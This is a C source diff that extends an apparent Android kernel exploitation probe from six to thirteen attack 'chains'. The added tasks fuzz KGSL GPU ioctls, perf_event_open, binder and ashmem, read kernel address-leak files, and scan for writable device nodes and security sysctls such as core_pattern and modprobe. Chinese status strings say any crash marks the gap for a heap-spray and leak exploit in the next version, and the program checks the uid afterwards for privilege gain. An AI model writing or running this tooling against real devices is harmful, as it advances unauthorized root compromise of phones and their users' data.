@@ -626,22 +626,229 @@ static void task_kgsl_props(int sec) {
     rep("    prop_ok=%ld prop_bad=%ld\n", ok, bad);
 }
 
+static void task_kgsl_scan(int sec) {
+    int fd = open("/dev/kgsl-3d0", O_RDWR);
+    if (fd < 0) { rep("    kgsl open errno=%d\n", errno); return; }
+    unsigned char *buf = calloc(1, 4096);
+    long long t0 = (long long)time(NULL);
+    long nonenotty = 0, enotty = 0, einval = 0, eperm = 0, efault = 0, other = 0;
+    unsigned int dirs[2] = {1u, 3u};
+    unsigned int szs[3] = {8u, 24u, 48u};
+    while (!g_stop && (long long)time(NULL) - t0 < sec) {
+        for (int d = 0; d < 2; d++) {
+            for (int z = 0; z < 3; z++) {
+                for (unsigned int nr = 0; nr <= 0x1f; nr++) {
+                    unsigned long cmd = ((unsigned long)dirs[d] << 30) | ((unsigned long)szs[z] << 16) | (0x09UL << 8) | nr;
+                    errno = 0;
+                    long r = ioctl(fd, cmd, buf);
+                    int e = errno;
+                    if (r == 0) { nonenotty++; rep("    hit cmd=0x%lx ret=0\n", cmd); }
+                    else if (e == ENOTTY) enotty++;
+                    else if (e == EINVAL) einval++;
+                    else if (e == EPERM || e == EACCES) eperm++;
+                    else if (e == EFAULT) efault++;
+                    else { other++; if (other < 12) rep("    odd cmd=0x%lx errno=%d\n", cmd, e); }
+                }
+            }
+        }
+    }
+    rep("    kgsl_scan ok=%ld notty=%ld einval=%ld eperm=%ld efault=%ld other=%ld\n", nonenotty, enotty, einval, eperm, efault, other);
+    free(buf);
+    close(fd);
+}
+
+static void task_perf(int sec) {
+    unsigned char attr[128];
+    long ok = 0, fail = 0;
+    int last = 0;
+    long long t0 = (long long)time(NULL);
+    while (!g_stop && (long long)time(NULL) - t0 < sec) {
+        for (int t = 0; t < 8; t++) {
+            memset(attr, 0, sizeof(attr));
+            *(uint32_t *)(attr) = (uint32_t)t;
+            *(uint32_t *)(attr + 4) = 128;
+            *(uint64_t *)(attr + 8) = (uint64_t)(t == 0 ? 0 : 1);
+            *(uint64_t *)(attr + 16) = 1;
+            errno = 0;
+            long r = syscall(__NR_perf_event_open, attr, 0, -1, -1, 0UL);
+            if (r >= 0) { ok++; close((int)r); }
+            else { fail++; last = errno; }
+        }
+        for (int t = 0; t < 4; t++) {
+            memset(attr, 0, sizeof(attr));
+            *(uint32_t *)(attr) = 1;
+            *(uint32_t *)(attr + 4) = 128;
+            *(uint64_t *)(attr + 8) = (uint64_t)(0x10000000 + t);
+            *(uint64_t *)(attr + 16) = 1;
+            errno = 0;
+            long r = syscall(__NR_perf_event_open, attr, 0, -1, -1, 0UL);
+            if (r >= 0) { ok++; close((int)r); }
+            else { fail++; last = errno; }
+        }
+    }
+    rep("    perf ok=%ld fail=%ld last_errno=%d\n", ok, fail, last);
+}
+
+static void task_binder_open(int sec) {
+    int fds[64];
+    int n = 0;
+    for (int i = 0; i < 64; i++) fds[i] = -1;
+    long long t0 = (long long)time(NULL);
+    long opened = 0, failed = 0, last = 0;
+    while (!g_stop && (long long)time(NULL) - t0 < sec) {
+        for (int i = 0; i < 64; i++) {
+            if (fds[i] >= 0) continue;
+            errno = 0;
+            int fd = open("/dev/binder", O_RDWR);
+            if (fd < 0) { failed++; last = errno; continue; }
+            fds[i] = fd;
+            opened++;
+            int e = 0;
+            binder_cmd(fd, 0x0000630cUL, 0, &e);
+        }
+        for (int i = 0; i < 64; i++) {
+            if (fds[i] >= 0) {
+                int e = 0;
+                binder_cmd(fds[i], 0x0000630dUL, 0, &e);
+                close(fds[i]);
+                fds[i] = -1;
+            }
+        }
+        n++;
+    }
+    for (int i = 0; i < 64; i++) if (fds[i] >= 0) close(fds[i]);
+    rep("    binder_open cycles=%d opened=%ld failed=%ld last_errno=%d\n", n, opened, failed, last);
+}
+
+static void task_ashmem_wide(int sec) {
+    long ok = 0, fail = 0, mm = 0, mf = 0;
+    int last = 0;
+    long long t0 = (long long)time(NULL);
+    size_t sizes[6] = {0, 1, 4096, 65536, 1048576, 268435456};
+    while (!g_stop && (long long)time(NULL) - t0 < sec) {
+        for (int i = 0; i < 6; i++) {
+            errno = 0;
+            int fd = open("/dev/ashmem", O_RDWR);
+            if (fd < 0) { fail++; last = errno; continue; }
+            char name[256];
+            memset(name, 'A', 255);
+            name[255] = 0;
+            ioctl(fd, 0x40087702UL, name);
+            errno = 0;
+            if (ioctl(fd, 0x40087703UL, sizes[i]) == 0) ok++;
+            else { fail++; last = errno; }
+            if (sizes[i] > 0 && sizes[i] <= 65536) {
+                errno = 0;
+                void *p = mmap(NULL, sizes[i], PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
+                if (p != MAP_FAILED) { mm++; munmap(p, sizes[i]); }
+                else mf++;
+            }
+            ioctl(fd, 0x7709UL, 0);
+            close(fd);
+        }
+    }
+    rep("    ashmem_wide set_ok=%ld set_fail=%ld mmap_ok=%ld mmap_fail=%ld last_errno=%d\n", ok, fail, mm, mf, last);
+}
+
+static void task_leak_surface(int sec) {
+    const char *paths[] = {
+        "/proc/self/syscall", "/proc/self/pagemap", "/proc/self/stat",
+        "/proc/self/wchan", "/proc/self/stack", "/proc/self/maps",
+        "/proc/self/numa_maps", "/proc/self/smaps", "/proc/self/auxv",
+        "/proc/self/io", "/proc/self/limits", "/proc/self/status",
+        "/proc/self/sched", "/proc/self/mountinfo", "/proc/net/unix",
+        "/sys/kernel/notes", "/sys/module/binder/sections/.text",
+        "/sys/module/binder/parameters/debug_mask"
+    };
+    int n = (int)(sizeof(paths) / sizeof(paths[0]));
+    for (int i = 0; i < n && !g_stop; i++) {
+        int fd = open(paths[i], O_RDONLY);
+        if (fd < 0) { rep("    %s = E%d\n", paths[i], errno); continue; }
+        char b[256];
+        ssize_t r = read(fd, b, 200);
+        if (r <= 0) { rep("    %s = open_ok read=%ld E%d\n", paths[i], (long)r, errno); close(fd); continue; }
+        b[r] = 0;
+        for (ssize_t k = 0; k < r; k++) if (b[k] == '\n') b[k] = ' ';
+        rep("    %s = %s\n", paths[i], b);
+        close(fd);
+    }
+}
+
+static void task_dev_probe(int sec) {
+    const char *nodes[] = {
+        "/dev/binder", "/dev/hwbinder", "/dev/vndbinder", "/dev/ashmem",
+        "/dev/kgsl-3d0", "/dev/kgsl-3d1", "/dev/ion", "/dev/dma_heap/system",
+        "/dev/tun", "/dev/ppp", "/dev/net/tun", "/dev/uinput", "/dev/input/event0",
+        "/dev/rtc0", "/dev/watchdog", "/dev/video0", "/dev/video1", "/dev/snd/controlC0",
+        "/dev/diag", "/dev/adsprpc-smd", "/dev/subsys_modem", "/dev/mem", "/dev/kmem",
+        "/dev/port", "/dev/kmsg", "/dev/console", "/dev/tty", "/dev/ptmx",
+        "/dev/fuse", "/dev/uhid", "/dev/vhost-net", "/dev/xt_qtaguid",
+        "/dev/block/sda", "/dev/block/sdf", "/dev/block/mmcblk0", "/dev/block/by-name/boot",
+        "/dev/selinux", "/dev/binderfs/binder", "/dev/cpu_dma_latency", "/dev/__properties__"
+    };
+    int n = (int)(sizeof(nodes) / sizeof(nodes[0]));
+    long open_ok = 0, ioctl_ok = 0;
+    for (int i = 0; i < n && !g_stop; i++) {
+        errno = 0;
+        int fd = open(nodes[i], O_RDWR);
+        if (fd < 0) { rep("    %s RW=E%d\n", nodes[i], errno); continue; }
+        open_ok++;
+        errno = 0;
+        long r = ioctl(fd, 0, 0);
+        if (r == 0) ioctl_ok++;
+        rep("    %s RW=ok ioctl0=%ld E%d\n", nodes[i], r, errno);
+        close(fd);
+    }
+    rep("    devs=%d open_ok=%ld ioctl_ok=%ld\n", n, open_ok, ioctl_ok);
+}
+
+static void task_sys_write(int sec) {
+    const char *paths[] = {
+        "/proc/sys/kernel/kptr_restrict", "/proc/sys/kernel/dmesg_restrict",
+        "/proc/sys/kernel/perf_event_paranoid", "/proc/sys/kernel/modprobe",
+        "/proc/sys/kernel/core_pattern", "/proc/sys/kernel/randomize_va_space",
+        "/proc/sys/kernel/yama/ptrace_scope", "/proc/sys/vm/mmap_min_addr",
+        "/sys/kernel/uevent_helper", "/proc/sys/net/core/rmem_max",
+        "/proc/sys/kernel/printk", "/proc/sysrq-trigger"
+    };
+    int n = (int)(sizeof(paths) / sizeof(paths[0]));
+    long wok = 0;
+    for (int i = 0; i < n && !g_stop; i++) {
+        errno = 0;
+        int fd = open(paths[i], O_WRONLY);
+        if (fd < 0) { rep("    W %s = E%d\n", paths[i], errno); continue; }
+        wok++;
+        rep("    W %s = OPEN\n", paths[i]);
+        close(fd);
+    }
+    rep("    sys_write opened=%ld\n", wok);
+    int fd = open("/proc/sysrq-trigger", O_WRONLY);
+    if (fd >= 0) close(fd);
+}
+
 int cmd_try(int argc, char **argv) {
     int sec = (argc > 1) ? atoi(argv[1]) : 60;
     if (sec < 20) sec = 60;
     if (sec > 600) sec = 600;
-    int per = sec / 6;
+    int per = sec / 13;
     if (per < 2) per = 2;
     g_stop = 0;
 
-    out_printf("=== 全向尝试 · 六条候选链一次跑完（全部隔离在子进程）===\n");
+    out_printf("=== 全向尝试 · 十三条链一次跑完（全部隔离在子进程）===\n");
     out_printf("T1 af_unix 垃圾环 close 风暴 + SCM_RIGHTS 插入\n");
     out_printf("T2 af_unix MSG_PEEK 取 fd 后保活再核对\n");
     out_printf("T3 af_unix MSG_PEEK 取 fd 后立刻丢弃再触发 gc\n");
     out_printf("T4 af_unix connect 与 close 同机交错\n");
     out_printf("T5 binder 命令风暴（0423 一族）\n");
     out_printf("T6 ashmem 边界 ioctl\n");
-    out_printf("每项 %d 秒，合计约 %d 秒。任何一项把子进程打崩，父进程会指名道姓报出来。\n", per, per * 6);
+    out_printf("T7 kgsl 属性全类型轮询\n");
+    out_printf("T8 kgsl 全部 ioctl 编号扫描（尺寸与方向变体）\n");
+    out_printf("T9 perf_event_open 全类型尝试\n");
+    out_printf("T10 binder 节点开合风暴\n");
+    out_printf("T11 ashmem 全尺寸边界\n");
+    out_printf("T12 内核地址泄漏面逐条读（syscall/pagemap/stack/sections）\n");
+    out_printf("T13 设备节点与 sysctl 可写面全扫\n");
+    out_printf("每项 %d 秒，合计约 %d 秒。任何一项把子进程打崩，父进程会指名道姓报出来。\n", per, per * 13);
 
     int pfd[2];
     if (pipe(pfd) != 0) {
@@ -681,6 +888,25 @@ int cmd_try(int argc, char **argv) {
         rep("T7 start kgsl props sec=%d\n", per);
         task_kgsl_props(per);
         rep("T7 done\n");
+        rep("T8 start kgsl scan sec=%d\n", per);
+        task_kgsl_scan(per);
+        rep("T8 done\n");
+        rep("T9 start perf sec=%d\n", per);
+        task_perf(per);
+        rep("T9 done\n");
+        rep("T10 start binder open sec=%d\n", per);
+        task_binder_open(per);
+        rep("T10 done\n");
+        rep("T11 start ashmem wide sec=%d\n", per);
+        task_ashmem_wide(per);
+        rep("T11 done\n");
+        rep("T12 start leak surface\n");
+        task_leak_surface(per);
+        rep("T12 done\n");
+        rep("T13 start devs and sysctl\n");
+        task_dev_probe(per);
+        task_sys_write(per);
+        rep("T13 done\n");
         close(pfd[1]);
         _exit(0);
     }
@@ -733,7 +959,7 @@ int cmd_try(int argc, char **argv) {
         out_printf("!!! 崩溃发生在 %s，信号 %d\n", stage, WTERMSIG(status));
         out_printf("!!! 这条就是缺口所在，下一版围绕它做堆喷与泄漏。\n");
     } else if (WIFEXITED(status)) {
-        out_printf("六面全部正常退出，没有可用的崩溃点。\n");
+        out_printf("十三面全部正常退出，没有可用的崩溃点。\n");
     }
     out_printf("uid_after=%d\n", (int)getuid());
     out_printf("alive\n");
